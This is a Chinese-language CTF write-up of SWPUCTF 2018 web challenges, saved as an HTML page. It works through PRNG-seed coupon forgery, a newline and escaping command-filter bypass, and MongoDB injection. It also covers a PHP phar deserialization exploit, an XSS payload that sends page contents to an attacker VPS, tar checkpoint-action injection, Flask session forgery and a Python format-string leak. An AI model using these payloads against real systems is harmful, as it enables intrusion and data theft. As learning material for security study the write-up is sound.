@@ -1,0 +1,566 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>2018swpuctf---web合集</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>2018swpuctf---web合集</h1>
+
+<div class="meta">
+
+作者：Decade
+
+<br>
+
+发布时间：2018-12-23 15:50:52
+
+<br>
+
+浏览：17160
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">2018swpuctf---web合集</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-12-23 15:50:52</span>
+<span class="meta_comments"><a href="articles-49151.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-12622.html" title="Decade" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Decade</a></span>
+                        <span class="meta_eyes">17160</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>TCV:0</p>
+<h1>前言</h1>
+<p>由于进入期末预习阶段，没时间打，只能赛后看看题，复现一下，感觉这个比赛web题的质量还是挺高的，明年一定不能错过。</p>
+<h3>用优惠码 买个 X ?</h3>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122315379c10a07d35d14e52.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122315379c10a07d35d14e52.png" class="size-full visible animated" width="480px"></a></div>
+&lt;!--more--&gt;<p></p>
+<p>这道题注册登陆之后会送一个优惠码，后台扫描得到www.zip，阅读源码</p>
+<pre><code>&lt;?php
+//生成优惠码
+$_SESSION['seed']=rand(0,999999999);
+function youhuima(){
+        mt_srand($_SESSION['seed']);
+    $str_rand = "abcdefghijklmnopqrstuvwxyz0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ";
+    $auth='';
+    $len=15;
+    for ( $i = 0; $i &lt; $len; $i++ ){
+        if($i&lt;=($len/2))
+              $auth.=substr($str_rand,mt_rand(0, strlen($str_rand) - 1), 1);
+        else
+              $auth.=substr($str_rand,(mt_rand(0, strlen($str_rand) - 1))*-1, 1);
+    }
+    setcookie('Auth', $auth);
+}
+//support
+        if (preg_match("/^\d+\.\d+\.\d+\.\d+$/im",$ip)){
+        if (!preg_match("/\?|flag|}|cat|echo|\*/i",$ip)){
+               //执行命令
+        }else {
+              //flag字段和某些字符被过滤!
+        }
+        }else{
+             // 你的输入不正确!
+        }
+?&gt;</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231539fbbbe509bc24afb7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231539fbbbe509bc24afb7.png" class="size-full visible animated" width="480px"></a></div>
+拿着它给的优惠码，返回竟然说要24位，源码里面只生成了15位，可以看到，生成验证码是随机的，而生成随机数的种子范围可知。
+参考：
+[url=<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fwonderkun.cc%2Findex.html%2F%3Fp%3D585" target="_blank">http://wonderkun.cc/index.html/?p=585</a>]<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fwonderkun.cc%2Findex.html%2F%3Fp%3D585" target="_blank">http://wonderkun.cc/index.html/?p=585</a>[/url]
+[url=<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.openwall.com%2Fphp_mt_seed%2F" target="_blank">https://www.openwall.com/php_mt_seed/</a>]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.openwall.com%2Fphp_mt_seed%2F" target="_blank">https://www.openwall.com/php_mt_seed/</a>[/url]<p></p>
+<p>于是按照wonderkun师傅文章里面去伪造优惠码。接下来就是命令执行了</p>
+<pre><code>if (preg_match("/^\d+\.\d+\.\d+\.\d+$/im",$ip))</code></pre>
+<p>参考：[url=<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fappleu0.sinaapp.com%2F%3Fp%3D146" target="_blank">http://appleu0.sinaapp.com/?p=146</a>]<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fappleu0.sinaapp.com%2F%3Fp%3D146" target="_blank">http://appleu0.sinaapp.com/?p=146</a>[/url]
+用%0a绕过</p>
+<pre><code>!preg_match("/\?|flag|}|cat|echo|\*/i",$ip))</code></pre>
+<p>这里过滤了通配符，跟flag等关键词，于是用编码的形式绕过。
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231540376dd6b995f8ee99.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231540376dd6b995f8ee99.png" class="size-full visible animated" width="480px"></a></div>
+一叶飘零师傅的payload(:tql<p></p>
+<pre><code>c\at /fl\ag</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181223154007f39499a75abd96.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181223154007f39499a75abd96.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>injection？？</h3>
+<p>直接参考：[url=<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwooyun.js.org%2Fdrops%2FMongodb%25E6%25B3%25A8%25E5%2585%25A5%25E6%2594%25BB%25E5%2587%25BB.html" target="_blank">https://wooyun.js.org/drops/Mongodb%E6%B3%A8%E5%85%A5%E6%94%BB%E5%87%BB.html</a>]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwooyun.js.org%2Fdrops%2FMongodb%25E6%25B3%25A8%25E5%2585%25A5%25E6%2594%25BB%25E5%2587%25BB.html" target="_blank">https://wooyun.js.org/drops/Mongodb%E6%B3%A8%E5%85%A5%E6%94%BB%E5%87%BB.html</a>[/url]
+只是验证码有点恶心
+注入出来的密码是：skmun
+登陆即可得到flag</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122315406e17df43761f34d7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122315406e17df43761f34d7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>simplephp</h3>
+<p>查看文件里有一个任意文件读取
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181223154111afecf3dabb8b22.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181223154111afecf3dabb8b22.png" class="size-full visible animated" width="480px"></a></div>
+下面给出重要的源码<p></p>
+<pre><code>#file.php
+
+ &lt;?php
+header("content-type:text/html;charset=utf-8"); 
+include 'function.php';
+include 'class.php';
+ini_set('open_basedir','/var/www/html/');
+$file = $_GET["file"] ? $_GET['file'] : "";
+if(empty($file)) {
+    echo "&lt;h2&gt;There is no file to show!&lt;h2/&gt;";
+}
+$show = new Show();
+if(file_exists($file)) {
+    $show-&gt;source = $file;
+    $show-&gt;_show();
+} else if (!empty($file)){
+    die('file doesn\'t exists.');
+}
+?&gt;</code></pre>
+<pre><code>#function.php
+
+&lt;?php
+//show_source(__FILE__);
+include "base.php";
+header("Content-type: text/html;charset=utf-8");
+error_reporting(0);
+function upload_file_do() {
+    global $_FILES;
+    $filename = md5($_FILES["file"]["name"].$_SERVER["REMOTE_ADDR"]).".jpg";
+    //mkdir("upload",0777);
+    if(file_exists("upload/" . $filename)) {
+        unlink($filename);
+    }
+    move_uploaded_file($_FILES["file"]["tmp_name"],"upload/" . $filename);
+    echo '&lt;script type="text/javascript"&gt;alert("上传成功!");&lt;/script&gt;';
+}
+function upload_file() {
+    global $_FILES;
+    if(upload_file_check()) {
+        upload_file_do();
+    }
+}
+function upload_file_check() {
+    global $_FILES;
+    $allowed_types = array("gif","jpeg","jpg","png");
+    $temp = explode(".",$_FILES["file"]["name"]);
+    $extension = end($temp);
+    if(empty($extension)) {
+        //echo "&lt;h4&gt;请选择上传的文件:" . "&lt;h4/&gt;";
+    }
+    else{
+        if(in_array($extension,$allowed_types)) {
+            return true;
+        }
+        else {
+            echo '&lt;script type="text/javascript"&gt;alert("Invalid file!");&lt;/script&gt;';
+            return false;
+        }
+    }
+}
+?&gt; </code></pre>
+<pre><code>#class.php
+
+ &lt;?php
+class C1e4r
+{
+    public $test;
+    public $str;
+    public function __construct($name)
+    {
+        $this-&gt;str = $name;
+    }
+    public function __destruct()
+    {
+        $this-&gt;test = $this-&gt;str;
+        echo $this-&gt;test;
+    }
+}
+
+class Show
+{
+    public $source;
+    public $str;
+    public function __construct($file)
+    {
+        $this-&gt;source = $file;
+        echo $this-&gt;source;
+    }
+    public function __toString()
+    {
+        $content = $this-&gt;str['str']-&gt;source;
+        return $content;
+    }
+    public function __set($key,$value)
+    {
+        $this-&gt;$key = $value;
+    }
+    public function _show()
+    {
+        if(preg_match('/http|https|file:|gopher|dict|\.\.|f1ag/i',$this-&gt;source)) {
+            die('hacker!');
+        } else {
+            highlight_file($this-&gt;source);
+        }
+
+    }
+    public function __wakeup()
+    {
+        if(preg_match("/http|https|file:|gopher|dict|\.\./i", $this-&gt;source)) {
+            echo "hacker~";
+            $this-&gt;source = "index.php";
+        }
+    }
+}
+class Test
+{
+    public $file;
+    public $params;
+    public function __construct()
+    {
+        $this-&gt;params = array();
+    }
+    public function __get($key)
+    {
+        return $this-&gt;get($key);
+    }
+    public function get($key)
+    {
+        if(isset($this-&gt;params[$key])) {
+            $value = $this-&gt;params[$key];
+        } else {
+            $value = "index.php";
+        }
+        return $this-&gt;file_get($value);
+    }
+    public function file_get($value)
+    {
+        $text = base64_encode(file_get_contents($value));
+        return $text;
+    }
+}
+?&gt; </code></pre>
+<p>文件上传目录是在web根目录，而且限制了文件后缀名，无解。</p>
+<pre><code>$show = new Show();
+if(file_exists($file)) {
+  $show-&gt;source = $file;
+  $show-&gt;_show();</code></pre>
+<p>这里new了一个类，然后会判断这个file文件是否存在
+这不就是熟悉的最近大火的phar吗？于是赶紧pop链</p>
+<pre><code>public function file_get($value)
+    {
+        $text = base64_encode(file_get_contents($value));
+        return $text;
+    }</code></pre>
+<pre><code>public function get($key)
+    {
+        if(isset($this-&gt;params[$key])) {
+            $value = $this-&gt;params[$key];
+        } else {
+            $value = "index.php";
+        }
+        return $this-&gt;file_get($value);
+    }</code></pre>
+<pre><code>public function __get($key)
+    {
+        return $this-&gt;get($key);
+    }</code></pre>
+<pre><code>public function __toString()
+    {
+        $content = $this-&gt;str['str']-&gt;source;
+        return $content;
+    }</code></pre>
+<pre><code>public function __destruct()
+    {
+        $this-&gt;test = $this-&gt;str;
+        echo $this-&gt;test;
+    }</code></pre>
+<pre><code>整个pop链找出来了
+1.利用C1e4r类的__destruct()中的echo this-&gt;test
+2.触发Show类的__toString()
+3.利用Show类的$content = $this-&gt;str['str']-&gt;source
+4.触发Test类的__get()
+5.成功利用file_get()读文件</code></pre>
+<p>exp如下</p>
+<pre><code>&lt;?php
+class C1e4r{
+    public $test;
+    public $str;
+}
+
+class Show
+{
+    public $source;
+    public $str;
+}
+
+class Test
+{
+    public $file;
+    public $params;
+
+}
+
+$a = new Test();
+$a-&gt;params = [
+    'source' =&gt; '/var/www/html/f1ag.php'
+];
+
+$b = new Show();
+$b-&gt;str['str'] = $a;
+
+$c = new C1e4r();
+$c-&gt;str = $b;
+
+$phar = new Phar("phar.phar"); //后缀名必须为phar
+$phar-&gt;startBuffering();
+$phar-&gt;setStub("&lt;?php __HALT_COMPILER(); ?&gt;");
+$phar-&gt;setMetadata($c); //将自定义的meta-data存入manifest
+$phar-&gt;addFromString("test.txt", "test"); //添加要压缩的文件
+//签名自动计算
+$phar-&gt;stopBuffering();
+
+copy('phar.phar','exp.gif');
+
+?&gt;</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122315410603bd17e7cf8759.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122315410603bd17e7cf8759.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>有趣的邮箱注册</h3>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231542ead6d49b7fb177f5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231542ead6d49b7fb177f5.png" class="size-full visible animated" width="480px"></a></div>
+filter_var可以绕过，XSS打后台cookie失败，于是选择读源码<p></p>
+<pre><code>xmlhttp=new XMLHttpRequest();
+xmlhttp.onreadystatechange=function()
+{
+    if (xmlhttp.readyState==4 &amp;&amp; xmlhttp.status==200)
+    {
+        document.location='http://vps:23333/?'+btoa(xmlhttp.responseText);
+    }
+}
+xmlhttp.open("GET","admin.php",true);
+xmlhttp.send();</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122315439a94614124c91250.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122315439a94614124c91250.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231543605dd164a2259963.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231543605dd164a2259963.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181223154303e383ea80c1e346.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181223154303e383ea80c1e346.png" class="size-full visible animated" width="480px"></a></div>
+发现一个任意命令执行的页面，之所以不能直接读flag，是因为flag页面权限是flag用户，所以不能直接读，然后列目录发现有一个md5目录，进去之后发现有一个上传页面。备份中backup.php<p></p>
+<pre><code>&lt;?php
+include("upload.php");
+echo "上传目录：" . $upload_dir . "&lt;br /&gt;";
+$sys = "tar -czf z.tar.gz *";
+chdir($upload_dir);
+system($sys);
+if(file_exists('z.tar.gz')){
+    echo "上传目录下的所有文件备份成功!&lt;br /&gt;";
+    echo "备份文件名: z.tar.gz";
+}else{
+    echo "未上传文件，无法备份！";
+}
+?&gt;</code></pre>
+<p>参考：[url=<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.freebuf.com%2Farticles%2Fsystem%2F176255.html" target="_blank">https://www.freebuf.com/articles/system/176255.html</a>]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.freebuf.com%2Farticles%2Fsystem%2F176255.html" target="_blank">https://www.freebuf.com/articles/system/176255.html</a>[/url]</p>
+<p>exp</p>
+<pre><code>decade.sh
+--checkpoint-action=exec=sh decade.sh
+--checkpoint=1
+
+decade.sh的内容为：
+cat /flag | base64</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231543fabe09f1be7ece84.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231543fabe09f1be7ece84.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>皇家线上赌场</h3>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231544f45a213cdd41fc0a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231544f45a213cdd41fc0a.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231544b059b8f3f0c06968.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231544b059b8f3f0c06968.png" class="size-full visible animated" width="480px"></a></div>
+题目给的信息如上，限制了..，所以需要利用绝对路径去读源码<p></p>
+<p>哪里得到源码?
+参考HCTF的一道题，/proc/self/environ</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122315443a51763db9cf43ae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122315443a51763db9cf43ae.png" class="size-full visible animated" width="480px"></a></div>
+发现500了
+换思路<p></p>
+<pre><code>/proc/self/mounts
+/proc/self/maps
+
+赛后收集一波
+/etc/profile
+/proc/pid/cmdline 进程启动命令
+/proc/pid/cwd 链接到进程当前**工作**目录
+/proc/pid/environ 进程环境变量列表
+/proc/pid/exe 链接到进程的执行命令文件
+/proc/pid/fd 包含进程相关的所有的文件描述符
+/proc/pid/maps 与进程相关的内存映射信息
+/proc/pid/mem 指代进程持有的内存,不可读
+/proc/pid/root 链接到进程的根目录
+/proc/pid/stat 进程的状态
+/proc/pid/statm 进程使用的内存的状态
+/proc/pid/status 进程状态信息,比stat/statm更具可读性
+/proc/self 链接到当前正在运行的进程</code></pre>
+<p>参考：[url=<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnblogs.com%2Fyouxin%2Fp%2F4980058.html" target="_blank">https://www.cnblogs.com/youxin/p/4980058.html</a>]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnblogs.com%2Fyouxin%2Fp%2F4980058.html" target="_blank">https://www.cnblogs.com/youxin/p/4980058.html</a>[/url]</p>
+<p>然后还是读不到源码，但是利用文章中的说的可以，读源码如下
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231544c63c442f560cdd3d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231544c63c442f560cdd3d.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231545434a36fd54e32483.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231545434a36fd54e32483.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code>/proc/self/cwd/app/views.py
+/proc/self/cwd/app/__init__.py</code></pre>
+<pre><code>def register_views(app):
+    @app.before_request
+    def reset_account():
+        if request.path == '/signup' or request.path == '/login':
+            return
+        uname = username=session.get('username')
+        u = User.query.filter_by(username=uname).first()
+        if u:
+            g.u = u
+            g.flag = 'swpuctf{xxxxxxxxxxxxxx}'
+            if uname == 'admin':
+                return
+            now = int(time())
+            if (now - u.ts &gt;= 600):
+                u.balance = 10000
+                u.count = 0
+                u.ts = now
+                u.save()
+                session['balance'] = 10000
+                session['count'] = 0
+
+    @app.route('/getflag', methods=('POST',))
+    @login_required
+    def getflag():
+        u = getattr(g, 'u')
+        if not u or u.balance &lt; 1000000:
+            return '{"s": -1, "msg": "error"}'
+        field = request.form.get('field', 'username')
+        mhash = hashlib.sha256(('swpu++{0.' + field + '}').encode('utf-8')).hexdigest()
+        jdata = '{{"{0}":' + '"{1.' + field + '}", "hash": "{2}"}}'
+        return jdata.format(field, g.u, mhash)
+</code></pre>
+<pre><code>from flask import Flask
+from flask_sqlalchemy import SQLAlchemy
+from .views import register_views
+from .models import db
+
+
+def create_app():
+    app = Flask(__name__, static_folder='')
+    app.secret_key = '9f516783b42730b7888008dd5c15fe66'
+    app.config['SQLALCHEMY_DATABASE_URI'] = 'sqlite:////tmp/test.db'
+    register_views(app)
+    db.init_app(app)
+    return app</code></pre>
+<p>有了sercet.key,伪造admin用户绕过balance的重置</p>
+<pre><code>正常
+python2 .\session解码.py .eJwVjDEOhDAMBP-yNYWPAGfnM8jETnNHkAhUiL8TRlNMNRcW_WtJjvihRoe0neVAfKvueT62nxdEZLcwstpoakEsE4dpIBuSSGBhcu4nIfmiw1l9L7q2JbRaE_cDRYgevw.XBycqQ.xptz8yGQs4gcFtXOVlx-HIpNOjQ
+
+{u'count': 0, u'username': u'asdasd', u'csrf_token': u'u'fed358ad5dad39df083640d4c9938980e8269097', u'balance': 10000.0}
+
+伪造
+python3 .\session真伪造.py encode -s '9f516783b42730b7888008dd5c15fe66' -t "{u'count':100000000, u'username': u'admin', u'csrf_token': u'fed358ad5dad39df083640d4c9938980e8269097', u'balance':1000000.0}"
+
+.eJw9zDsOg0AMRdG9vBpFDgPEZjORM_ZICDASnyrK3hMocstT3DdeOmlkR3-nqxtVyMsR-1_olG0tz30ZPdCjuKWW1VpTS2KFOHUNWZNFEguTc90JyQMVjs3X0Pm3h9o8BD5fN6wglw.XBydjw.Ni0v9hK2Yz4UAbtxtS6qW0jMC1I</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231545d861343dfd076a3b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231545d861343dfd076a3b.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181223154586158fa88f9d5686.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181223154586158fa88f9d5686.png" class="size-full visible animated" width="480px"></a></div>
+一看就是python格式化字符串的漏洞,我们要找到g对象，然后读g.flag。
+参考:[url=<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fxz.aliyun.com%2Ft%2F3569%23toc-1" target="_blank">https://xz.aliyun.com/t/3569#toc-1</a>]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fxz.aliyun.com%2Ft%2F3569%23toc-1" target="_blank">https://xz.aliyun.com/t/3569#toc-1</a>[/url]
+结合tips<p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231545e21f9cf5715cf902.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231545e21f9cf5715cf902.png" class="size-full visible animated" width="480px"></a></div>
+下面是找链过程
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231546ab77d27b98ea6944.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231546ab77d27b98ea6944.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>结合源码</p>
+<pre><code>from .models import db</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122315464e31ef9ef4bc82e7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122315464e31ef9ef4bc82e7.png" class="size-full visible animated" width="480px"></a></div>
+结合源码<p></p>
+<pre><code>def register_views(app):
+    @app.before_request
+    def reset_account():</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18122315462dc1a209e48aa409.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18122315462dc1a209e48aa409.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812231547c686b2755f215af3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812231547c686b2755f215af3.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>附上smile大师傅的payload</p>
+<pre><code>field=__class__.save.__globals__[db].__class__.__init__.__globals__[current_app].__dict__[view_functions][index].__globals__[g].flag</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181223154762984ee389695ceb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181223154762984ee389695ceb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h1>Final</h1>
+<p>期末预习压力山大，做做题放松放松，继续滚去预习.jpg</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/26/22_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12622.html"><span>Decade</span></a><span class="posts">5篇文章</span><span class="posts">32篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
